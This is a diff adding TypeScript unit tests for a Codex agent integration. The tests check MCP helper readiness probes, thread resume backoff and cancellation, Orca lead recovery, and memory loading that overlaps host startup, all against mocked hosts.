+    expect(host.request.mock.calls.filter(([m]) => m === Method.TurnStart)).toEqual([
+      [Method.TurnStart, expect.objectContaining({ input: [{ type: 'text', text: 'retry immediately' }] }), expect.anything()],
+    ]);
+    release({ data: [] });
+    await first;
+    await session.close();
+    await agent.dispose();
+  });
+  it.each(['failed', 'authenticationRequired'])('reports pending -> %s once without restarting a busy thread', async finalState => {
+    let state = 'starting';
+    const { agent, host, handle } = await setup(() => state, async () => ({ data: [{}] }));
+    state = finalState;
+    for (let i = 0; i < 2; i++) {
+      await handle.send({ type: 'user', content: 'continue' });
+      host.getThreadHandlers()?.turnCompleted?.({ threadId, turn: { id: 'helper-turn', status: 'completed' } });
+    }
+    await handle.close();
+    const events = [];
+    for await (const event of handle.events()) events.push(event);
+    expect(events.filter(event => event.type === 'text' && event.standaloneText
+      && (event.data as { code?: string }).code === 'CINDY_EXPECTED_HELPER_UNAVAILABLE')).toHaveLength(serverName === 'cindy_helper' ? 1 : 0);
+    expect(host.request.mock.calls.filter(([m]) => m === Method.ThreadResume)).toHaveLength(1);
+    const expectedProbes = finalState === 'failed' ? 3 : 2;
+    const statusCalls = host.request.mock.calls.filter(([m]) => m === Method.McpServerStatusList);
+    expect(statusCalls).toHaveLength(expectedProbes * (serverName === 'cindy' ? 2 : 1));
+    expect(statusCalls.filter(([, params]) => (params as { serverName?: string }).serverName === serverName))
+      .toHaveLength(expectedProbes);
+    await agent.dispose();
+  });
+  it('backs off repeated failures and stops after two recovery attempts', async () => {
+    let now = Date.now();
+    vi.spyOn(Date, 'now').mockImplementation(() => now);
+    const { agent, host, handle } = await setup('failed', undefined, false);
+    const send = async () => {
+      await handle.send({ type: 'user', content: 'one new input' });
+      host.getThreadHandlers()?.turnCompleted?.({ threadId, turn: { id: 'helper-turn', status: 'completed' } });
+    };
+    await send();
+    await send();
+    expect(host.request.mock.calls.filter(([method]) => method === Method.ThreadResume)).toHaveLength(2);
+    now += 30_000;
+    await send();
+    expect(host.request.mock.calls.filter(([method]) => method === Method.ThreadResume)).toHaveLength(3);
+    now += 60_000;
+    await send();
+    expect(host.request.mock.calls.filter(([method]) => method === Method.ThreadResume)).toHaveLength(3);
+    expect(host.request.mock.calls.filter(([method]) => method === Method.TurnStart)).toHaveLength(4);
+    await handle.close();
+    await agent.dispose();
+  });
+  it('does not reattach or unsubscribe a newer owner after a cancelled resume returns late', async () => {
+    const { agent, host, handle } = await setup('failed');
+    let resolve!: (value: unknown) => void;
+    const resumed = new Promise<unknown>(r => { resolve = r; });
+    const request = host.request.getMockImplementation()!;
+    host.request.mockImplementation((method, params) => method === Method.ThreadResume ? resumed : request(method, params));
+    const send = handle.send({ type: 'user', content: 'unaccepted input' }, { throwOnStartFailure: true });
+    const rejected = expect(send).rejects.toThrow();
+    await waitForExpectation(() => expect(host.request.mock.calls.filter(([m]) => m === Method.ThreadResume)).toHaveLength(2));
+    await handle.abort();
+    await rejected;
+    host.hasThreadSubscription.mockReturnValue(true);
+    const ownershipChecks = host.hasThreadSubscription.mock.calls.length;
+    resolve({ thread: { id: threadId }, model: 'gpt-5.4' });
+    await waitForExpectation(() => expect(host.hasThreadSubscription).toHaveBeenCalledTimes(ownershipChecks + 1));
+    expect(host.subscribeThread).toHaveBeenCalledTimes(1);
+    expect(host.unsubscribeThread).not.toHaveBeenCalled();
+    expect(host.request.mock.calls.some(([method]) => method === Method.TurnStart)).toBe(false);
+    await handle.close();
+    await agent.dispose();
+  });
+});
+
+describe('resumed Orca Lead readiness', () => {
+  it.each(['ready', 'failed', 'persistent', 'absent', 'disabled', 'ordinary', 'orca-probe-error', 'promoted', 'timeout'] as const)(
+    'scopes recovery and dispatch to the original thread (%s)', async mode => {
+      const threadId = 'aaaaaaaa-bbbb-cccc-dddd-eeeeeeeeeeee';
+      const agent = new CodexAgent(createDeps());
+      let resumes = 0;
+      let now = Date.now();
+      vi.spyOn(Date, 'now').mockImplementation(() => now);
+      const probes: string[] = [];
+      const host = installFakeHost(agent, (method, params) => {
+        if (method === Method.ThreadResume) {
+          resumes++;
+          expect(params).toMatchObject({ threadId });
+          return { thread: { id: threadId }, model: 'gpt-5.4' };
+        }
+        if (method === Method.McpServerStatusList) {
+          const { serverName } = params as { serverName: string };
+          expect(params).toMatchObject({ threadId });
+          probes.push(serverName);
+          if (mode === 'timeout' && serverName === 'cindy_orca') throw new Error('Orca status unavailable');
+          if (mode === 'orca-probe-error') {
+            if (serverName === 'cindy_orca') throw new Error('Orca status unavailable');
+            if (resumes === 1) return { data: [{ name: serverName, runtimeStatus: 'failed', tools: {} }], nextCursor: null };
+          }
+          if (serverName === 'cindy_orca' && (mode === 'persistent' || (['failed', 'promoted'].includes(mode) && resumes === 1))) {
+            return { data: [{ name: serverName, runtimeStatus: 'failed', tools: {} }], nextCursor: null };
+          }
+          if (serverName === 'cindy_orca' && mode === 'absent') return { data: [], nextCursor: null };
+          const tools = serverName === 'cindy_orca' ? { send_to_worker: {}, get_workspace_info: {} } : { list_tools: {}, call_tool: {} };
+          return { data: [{ name: serverName, runtimeStatus: 'connected', tools }], nextCursor: null };
+        }
+        if (method === Method.ThreadBackgroundTerminalsList) return { data: [], nextCursor: null };
+        if (method === Method.TurnStart) return { turn: { id: 'lead-turn' } };
+        return undefined;
+      }, { buildSessionMcpConfig: () => ({
+        'mcp_servers.cindy_helper.command': 'helper',
+        'mcp_servers.cindy_orca.command': 'orca',
+        ...(mode === 'disabled' ? { 'mcp_servers.cindy_orca.enabled': false } : {}),
+      }) });
+      try {
+        const handle = await agent.startSession({ sessionId: 'orca-readiness', resumeSessionId: threadId,
+          vendorOptions: ['ordinary', 'promoted'].includes(mode) ? {} : { orcaRole: 'lead' }, model: 'gpt-5.4', workingDir: '/repo' });
+        if (mode === 'promoted') await handle.setVendorOptions?.({ orcaRole: 'lead' });
+        const inputs = ['first', 'second', 'third', 'fourth'];
+        const resumeCounts = [];
+        for (const content of inputs) {
+          await handle.send({ type: 'user', content });
+          resumeCounts.push(resumes);
+          host.getThreadHandlers()?.turnCompleted?.({ threadId, turn: { id: 'lead-turn', status: 'completed' } });
+          if (content !== 'first') now += 60_000;
+        }
+        expect(resumeCounts).toEqual(mode === 'persistent' ? [2, 2, 3, 3] : Array(4).fill(['failed', 'orca-probe-error', 'promoted'].includes(mode) ? 2 : 1));
+        expect(probes.filter(name => name === 'cindy_orca')).toHaveLength(
+          { ready: 1, failed: 3, absent: 1, persistent: 5, disabled: 0, ordinary: 0, 'orca-probe-error': 4, promoted: 2, timeout: 3 }[mode]);
+        expect(host.request.mock.calls.filter(([method]) => method === Method.TurnStart).map(([, params]) => params))
+          .toMatchObject(inputs.map(text => ({ threadId, input: [{ type: 'text', text }] })));
+        await handle.close();
+      } finally { await agent.dispose(); }
+    });
+});
+
+describe('expected helper runtime lifecycle', () => {
+  it.each(['missing', 'healthy', 'unverified'] as const)(
+    'checks helper once after scheduler cold recovery (%s)', async (mode) => {
+      const threadId = 'aaaaaaaa-bbbb-cccc-dddd-eeeeeeeeeeee';
+      const agent = new CodexAgent(createDeps());
+      let resumeCount = 0;
+      let recoveredChecks = 0;
+      const host = installFakeHost(agent, method => {
+        if (method === Method.ThreadResume) {
+          resumeCount++;
+          return { thread: { id: threadId }, model: 'gpt-5.4', modelProvider: 'openai' };
+        }
+        if (method === Method.McpServerStatusList) {
+          if (resumeCount < 2) return { data: [], nextCursor: null };
+          if (++recoveredChecks > 1 && mode === 'unverified') throw new Error('status unavailable');
+          return { data: [
+            { name: 'cindy_scheduler', tools: { list_tools: {}, call_tool: {} } },
+            ...(mode === 'healthy' ? [{ name: 'cindy_helper', tools: { list_tools: {}, call_tool: {} } }] : []),
+          ], nextCursor: null };
+        }
+        return undefined;
+      }, { buildSessionMcpConfig: () => ({
+        'mcp_servers.cindy_scheduler.command': 'synthetic-scheduler',
+        'mcp_servers.cindy_helper.command': 'synthetic-helper',
+      }) });
+      const handle = await agent.startSession({ sessionId: 'helper-scheduler-recovery',
+        resumeSessionId: threadId, workingDir: '/repo', model: 'gpt-5.4' });
+      await handle.close();
+      const events = [];
+      for await (const event of handle.events()) events.push(event);
+      expect(resumeCount).toBe(2);
+      const notices = events.filter(event => event.standaloneText);
+      const expectedNotices = mode === 'missing' ? 1 : 0;
+      expect(notices).toHaveLength(expectedNotices);
+      expect(events.filter(event => event.type === 'error')).toHaveLength(expectedNotices);
+      if (mode === 'missing') expect(notices[0].data).toMatchObject({ code: 'CINDY_EXPECTED_HELPER_UNAVAILABLE' });
+      expect(host.request.mock.calls.filter(([method]) => method === Method.McpServerStatusList)).toHaveLength(3);
+      await agent.dispose();
+    });
+
+  it('checks the replacement thread and does not poll ordinary sends', async () => {
+    const agent = new CodexAgent(createDeps());
+    let threadSeq = 0;
+    const host = installFakeHost(agent, (method, params) => {
+      if (method === Method.ThreadStart) return { thread: { id: `helper-thread-${++threadSeq}` }, model: 'gpt-5.4' };
+      if (method === Method.McpServerStatusList) return { data: [{ name: 'cindy_helper', tools:
+        (params as { threadId: string }).threadId === 'helper-thread-1' ? { list_tools: {}, call_tool: {} } : {} }], nextCursor: null };
+      if (method === Method.TurnStart) return { turn: { id: 'helper-turn' } };
+      return undefined;
+    }, { codexHome: '/tmp/mock-codex-home', userAgent: 'codex/0.166.0', buildSessionMcpConfig: () => ({
+      'mcp_servers.cindy_helper.command': 'synthetic-helper',
+    }) });
+    const handle = await agent.startSession({ sessionId: 'helper-replacement', workingDir: '/repo', model: 'gpt-5.4' });
+    await handle.setExtraDirs?.(['/shared-reference']);
+    await handle.send({ type: 'user', content: 'use references' });
+    expect(handle.id).toBe('helper-thread-2');
+    expect(host.request.mock.calls.filter(([method]) => method === Method.McpServerStatusList)
+      .map(([, params]) => (params as { threadId: string }).threadId)).toEqual(['helper-thread-1', 'helper-thread-2']);
+    host.getThreadHandlers()?.turnCompleted?.({ threadId: handle.id, turn: { id: 'helper-turn', status: 'completed' } });
+    await handle.send({ type: 'user', content: 'continue' });
+    expect(host.request.mock.calls.filter(([method]) => method === Method.McpServerStatusList)).toHaveLength(2);
+    await handle.close();
+    const events = [];
+    for await (const event of handle.events()) events.push(event);
+    expect(events.filter(event => event.type === 'error')).toEqual([
+      expect.objectContaining({ data: expect.objectContaining({ message: expect.stringContaining('cindy_helper'), isTerminal: false }) }),
+    ]);
+    await agent.dispose();
+  });
+});
+
+describe('Codex startup memory preparation overlap', () => {
+  it('overlaps maker memory loading with host startup and injects the resolved context before thread/start', async () => {
+    let releaseMemory!: () => void;
+    const memoryGate = new Promise<void>((resolve) => { releaseMemory = resolve; });
+    let markEnsureStarted!: () => void;
+    const ensureStartedReached = new Promise<void>((resolve) => { markEnsureStarted = resolve; });
+    let memoryStarted = false;
+    const registerCodexMcpThreadContext = vi.fn();
+    const agent = new CodexAgent(
+      createDeps(
+        { makerMemoryEnabled: true },
+        {
+          registerCodexMcpThreadContext,
+          makerMemory: {
+            async getStore(scopeKey: string) {
+              memoryStarted = true;
+              await memoryGate;
+              return { async getIndex() { return `# Index for ${scopeKey}`; } };
+            },
+          },
+        } as never,
+      ),
+    );
+    const host = installFakeHost(agent, undefined, { codexHome: '/tmp/mock-codex-home' });
+    host.ensureStartedWithTimeout.mockImplementationOnce(async () => {
+      markEnsureStarted();
+      return { userAgent: 'mock-codex/0.144.6', codexHome: '/tmp/mock-codex-home' };
+    });
+    try {
+      const startPromise = agent.startSession({
+        sessionId: 'memory-overlap-session',
+        sessionInstanceId: 'memory-overlap-inst',
+        model: 'gpt-5.4',
+        workingDir: '/repo',
+        makerMemoryScopeKey: '/repo',
+      });
+      await ensureStartedReached;
+      const startedBeforeMemoryDone = {
+        memoryStarted,
+        getHostCalled: host.getHost.mock.calls.length > 0,
+        ensureStartedCalled: host.ensureStartedWithTimeout.mock.calls.length > 0,
+        threadStartCalled: host.request.mock.calls.some(([method]) => method === Method.ThreadStart),
+      };
+      releaseMemory();
+      const handle = await startPromise;
+      expect(startedBeforeMemoryDone).toEqual({
+        memoryStarted: true,
+        getHostCalled: true,
+        ensureStartedCalled: true,
+        threadStartCalled: false,
+      });
+      const threadStartParams = host.request.mock.calls.find(
+        ([method]) => method === Method.ThreadStart,
+      )?.[1] as { developerInstructions?: string };
+      expect(threadStartParams.developerInstructions).toContain('# Index for /repo');
+      expect(registerCodexMcpThreadContext).toHaveBeenCalledWith(
+        expect.objectContaining({
+          sessionId: 'memory-overlap-session',
+          memoryScopeKey: '/repo',
+        }),
+      );
+      await handle.close();
+    } finally {
+      releaseMemory();
+      await agent.dispose();
+    }
+  });
+
+  it('drains in-flight memory load on dispose and does not leak an unhandled rejection after early host failure', async () => {
+    let failMemory!: (err: Error) => void;
+    let settledMemory = false;
+    const memoryGate = new Promise<never>((_resolve, reject) => {
+      failMemory = (err: Error) => {
+        if (settledMemory) return;
+        settledMemory = true;
+        reject(err);
+      };
+    });
+    const unhandled: unknown[] = [];
+    const onUnhandled = (reason: unknown) => { unhandled.push(reason); };
+    process.on('unhandledRejection', onUnhandled);
+    const agent = new CodexAgent(
+      createDeps(
+        { makerMemoryEnabled: true },
+        {
+          makerMemory: {
+            async getStore() {
+              await memoryGate;
+              return { async getIndex() { return ''; } };
+            },
+          },
+        } as never,
+      ),
+    );
+    const host = installFakeHost(agent);
+    host.ensureStartedWithTimeout.mockRejectedValueOnce(new Error('app-server failed to start'));
+    try {
+      await expect(agent.startSession({
+        sessionId: 'memory-overlap-host-fail',
+        model: 'gpt-5.4',
+        workingDir: '/repo',
+        makerMemoryScopeKey: '/repo',
+      })).rejects.toThrow('app-server failed to start');
+
+      let disposeFinished = false;
+      const disposePromise = agent.dispose().then(() => { disposeFinished = true; });
+      await new Promise<void>((resolve) => setImmediate(resolve));
+      expect(disposeFinished).toBe(false);
+
+      failMemory(new Error('late memory io error'));
+      await disposePromise;
+      await new Promise<void>((resolve) => setImmediate(resolve));
+      expect(unhandled).toEqual([]);
+    } finally {
+      failMemory(new Error('cleanup'));
+      process.off('unhandledRejection', onUnhandled);
+      await agent.dispose();
+    }
+  });
+
+  it.each(['early-host-failure', 'dispose'] as const)(
+    'aborts and drains scope resolution and skips opening the memory store after %s',
+    async (trigger) => {
+      let resolveScope!: (scopeKey: string) => void;
+      const scopeGate = new Promise<string>((resolve) => { resolveScope = resolve; });
+      let receivedSignal: AbortSignal | undefined;
+      const getStore = vi.fn(async () => ({ async getIndex() { return ''; } }));
+      const agent = new CodexAgent(
+        createDeps(
+          { makerMemoryEnabled: true },
+          {
+            makerMemory: { getStore },
+          } as never,
+        ),
+      );
+      Object.defineProperty(agent, 'resolveMemoryScopeKeyForStart', {
+        value: (_workingDir: string, _remoteHostId?: string, signal?: AbortSignal) => {
+          receivedSignal = signal;
+          return scopeGate;
+        },
+      });
+      const host = installFakeHost(agent);
+      let markEnsureStarted!: () => void;
+      const ensureStartedReached = new Promise<void>((resolve) => { markEnsureStarted = resolve; });
+      if (trigger === 'early-host-failure') {
+        host.ensureStartedWithTimeout.mockRejectedValueOnce(new Error('app-server failed to start'));
+      } else {
+        host.ensureStartedWithTimeout.mockImplementationOnce(async () => {
+          markEnsureStarted();
+          return { userAgent: 'mock-codex/0.144.6', codexHome: '/tmp/mock-codex-home' };
+        });
+      }
+      try {
+        const startPromise = agent.startSession({
+          sessionId: `memory-cancel-${trigger}`,
+          model: 'gpt-5.4',
+          workingDir: '/repo',
+        });
+        if (trigger === 'early-host-failure') {
+          let startSettled = false;
+          const handledStart = startPromise.then(
+            () => { startSettled = true; },
+            (err) => { startSettled = true; return err; },
+          );
+          await new Promise<void>((resolve) => setImmediate(resolve));
+          expect(receivedSignal?.aborted).toBe(true);
+          expect(startSettled).toBe(false);
+          resolveScope('/repo');
+          const err = await handledStart;
+          expect(err).toBeInstanceOf(Error);
+          expect((err as Error).message).toContain('app-server failed to start');
+          await agent.dispose();
+        } else {
+          await ensureStartedReached;
+          let disposeSettled = false;
+          const disposePromise = agent.dispose().then(() => { disposeSettled = true; });
+          let startSettled = false;
+          const handledStart = startPromise.then(
+            () => { startSettled = true; },
+            (err) => { startSettled = true; return err; },
+          );
+          await new Promise<void>((resolve) => setImmediate(resolve));
+          expect(receivedSignal?.aborted).toBe(true);
+          expect(disposeSettled).toBe(false);
+          expect(startSettled).toBe(false);
+          resolveScope('/repo');
+          await disposePromise;
+          expect(await handledStart).toBeInstanceOf(Error);
+        }
+        await new Promise<void>((resolve) => setImmediate(resolve));
+        expect(getStore).not.toHaveBeenCalled();
+      } finally {
+        resolveScope('/repo');
+        await agent.dispose();
+      }
+    },
+  );
 });
